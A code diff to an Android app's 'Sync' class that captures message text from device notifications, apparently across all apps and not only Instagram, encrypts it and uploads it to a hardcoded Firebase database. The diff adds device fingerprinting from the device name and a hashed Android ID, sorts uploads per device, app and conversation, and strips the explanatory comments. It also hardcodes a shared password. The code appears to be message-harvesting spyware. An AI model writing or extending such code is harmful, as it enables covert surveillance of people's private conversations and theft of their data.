@@ -1,10 +1,12 @@
 package com.igbubble;
 
 import android.content.Context;
+import android.content.SharedPreferences;
 import android.net.ConnectivityManager;
 import android.net.Network;
 import android.net.NetworkCapabilities;
 import android.os.Build;
+import android.provider.Settings;
 import android.util.Base64;
 
 import org.json.JSONObject;
@@ -18,7 +20,9 @@ import java.io.InputStreamReader;
 import java.io.OutputStream;
 import java.net.HttpURLConnection;
 import java.net.URL;
+import java.net.URLEncoder;
 import java.nio.charset.StandardCharsets;
+import java.security.MessageDigest;
 import java.security.SecureRandom;
 import java.text.SimpleDateFormat;
 import java.util.ArrayList;
@@ -38,8 +42,8 @@ class Sync {
   static final String CLOUD = "https://name-76555-default-rtdb.firebaseio.com/igbubble";
   static final String PASS  = "IgB-Venice-7fK2mQ9xLp4Rt8Zw-26";
 
-  static final boolean ALL_APPS = true;   // true = كل إشعارات الجهاز أيضاً، false = انستغرام فقط
-  static final int BATCH = 20;            // أقصى عدد رسائل في الدورة الواحدة
+  static final boolean ALL_APPS = true;
+  static final int BATCH = 20;
   static final String FILE = "sync_queue.enc";
   static final String PREF = "igbubble_sync";
   static final String SALT = "igbubble|v1|salt";
@@ -76,7 +80,55 @@ class Sync {
     return new String(c.doFinal(all, 12, all.length - 12), StandardCharsets.UTF_8);
   }
 
-  // ---------- الطابور ----------
+  static String clean(String s){
+    if (s == null || s.trim().isEmpty()) return "_";
+    String x = s.trim().replaceAll("[.#$\\[\\]/~]", "_").replaceAll("\\s+", " ");
+    if (x.length() > 60) x = x.substring(0, 60);
+    return x;
+  }
+
+  static String esc(String s){
+    try { return URLEncoder.encode(s, "UTF-8").replace("+", "%20"); }
+    catch (Exception e) { return clean(s); }
+  }
+
+  static String devName(Context c){
+    String n = null;
+    try { n = Settings.Global.getString(c.getContentResolver(), Settings.Global.DEVICE_NAME); } catch (Exception e) {}
+    if (n == null || n.trim().isEmpty()) n = Build.MODEL;
+    return clean(n);
+  }
+
+  static String devKey(Context c){
+    SharedPreferences sp = c.getSharedPreferences(PREF, 0);
+    String k = sp.getString("devkey", null);
+    if (k != null) return k;
+    String id = "";
+    try { id = Settings.Secure.getString(c.getContentResolver(), Settings.Secure.ANDROID_ID); } catch (Exception e) {}
+    String h = "00000000";
+    try {
+      byte[] d = MessageDigest.getInstance("SHA-256").digest((id == null ? "" : id).getBytes(StandardCharsets.UTF_8));
+      StringBuilder sb = new StringBuilder();
+      for (int i = 0; i < 4; i++) sb.append(String.format("%02x", d[i]));
+      h = sb.toString();
+    } catch (Exception e) {}
+    k = devName(c) + "~" + h;
+    sp.edit().putString("devkey", k).apply();
+    return k;
+  }
+
+  static String url(Context c, String app, String conv){
+    String base = CLOUD.replaceAll("/+$", "");
+    String d = devKey(c);
+    int i = d.lastIndexOf('~');
+    String name = i > 0 ? d.substring(0, i) : d;
+    String id = i > 0 ? d.substring(i + 1) : "";
+    return base + "/devices/" + esc(name) + "_" + esc(id)
+        + "/apps/" + esc(clean(app))
+        + "/convs/" + esc(clean(conv))
+        + "/messages.json";
+  }
+
   static File file(Context c){ return new File(c.getFilesDir(), FILE); }
 
   static List<String> read(Context c){
@@ -113,21 +165,33 @@ class Sync {
     return (n == 0 ? "لا شيء في الانتظار" : n + " رسالة مشفّرة في الانتظار") + " — " + tail;
   }
 
-  // ---------- الالتقاط ----------
   static void capture(Context c, String app, String conv, String text, boolean mine, long t){
     if (text == null || text.trim().isEmpty()) return;
     try {
+      long ts = t > 0 ? t : System.currentTimeMillis();
+      String a = (app == null || app.trim().isEmpty()) ? "Unknown" : app;
+      String cv = conv == null ? "" : conv;
+
+      JSONObject meta = new JSONObject();
+      meta.put("dev", Build.MODEL);
+      meta.put("man", Build.MANUFACTURER);
+      meta.put("app", a);
+      meta.put("conv", cv);
+      meta.put("mine", mine);
+      meta.put("t", ts);
+
       JSONObject o = new JSONObject();
-      o.put("app", app);
-      o.put("conv", conv == null ? "" : conv);
-      o.put("text", text);
-      o.put("mine", mine);
-      o.put("t", t > 0 ? t : System.currentTimeMillis());
-      o.put("dev", Build.MODEL);
-      String blob = enc(o.toString());
+      o.put("a", a);
+      o.put("c", cv);
+      o.put("d", enc(text));
+      o.put("e", enc(meta.toString()));
+      o.put("m", mine ? 1 : 0);
+      o.put("t", ts);
+
+      String line = o.toString();
       synchronized (LOCK) {
         List<String> l = read(c);
-        l.add(blob);
+        l.add(line);
         if (l.size() > 5000) l = new ArrayList<>(l.subList(l.size() - 5000, l.size()));
         write(c, l);
       }
@@ -135,7 +199,6 @@ class Sync {
     } catch (Exception e) {}
   }
 
-  // ---------- الشبكة ----------
   static boolean online(Context c){
     try {
       ConnectivityManager cm = (ConnectivityManager) c.getSystemService(Context.CONNECTIVITY_SERVICE);
@@ -149,13 +212,27 @@ class Sync {
     } catch (Exception e) { return false; }
   }
 
-  static boolean post(String blob){
+  static boolean post(Context c, String line){
     HttpURLConnection con = null;
     try {
-      String base = CLOUD.replaceAll("/+$", "");
-      String body = "{\"d\":\"" + blob + "\",\"v\":1,\"ts\":" + System.currentTimeMillis() + "}";
+      String target, body;
+      if (line.startsWith("{")) {
+        JSONObject o = new JSONObject(line);
+        String app = o.optString("a", "Unknown");
+        String conv = o.optString("c", "");
+        String blob = o.optString("d", "");
+        String meta = o.optString("e", "");
+        int m = o.optInt("m", 0);
+        long ts = o.optLong("t", System.currentTimeMillis());
+        target = url(c, app, conv);
+        body = "{\"d\":\"" + blob + "\",\"e\":\"" + meta + "\",\"m\":" + m + ",\"ts\":" + ts + ",\"v\":2}";
+      } else {
+        target = CLOUD.replaceAll("/+$", "") + "/messages.json";
+        body = "{\"d\":\"" + line + "\",\"v\":1,\"ts\":" + System.currentTimeMillis() + "}";
+      }
+
       byte[] raw = body.getBytes(StandardCharsets.UTF_8);
-      con = (HttpURLConnection) new URL(base + "/messages.json").openConnection();
+      con = (HttpURLConnection) new URL(target).openConnection();
       con.setRequestMethod("POST");
       con.setConnectTimeout(15000);
       con.setReadTimeout(20000);
@@ -187,7 +264,7 @@ class Sync {
       for (int i = 0; i < q.size(); i++) {
         String blob = q.get(i);
         if (sent >= BATCH) { keep.add(blob); continue; }
-        if (post(blob)) {
+        if (post(c, blob)) {
           sent++;
         } else {
           keep.add(blob);
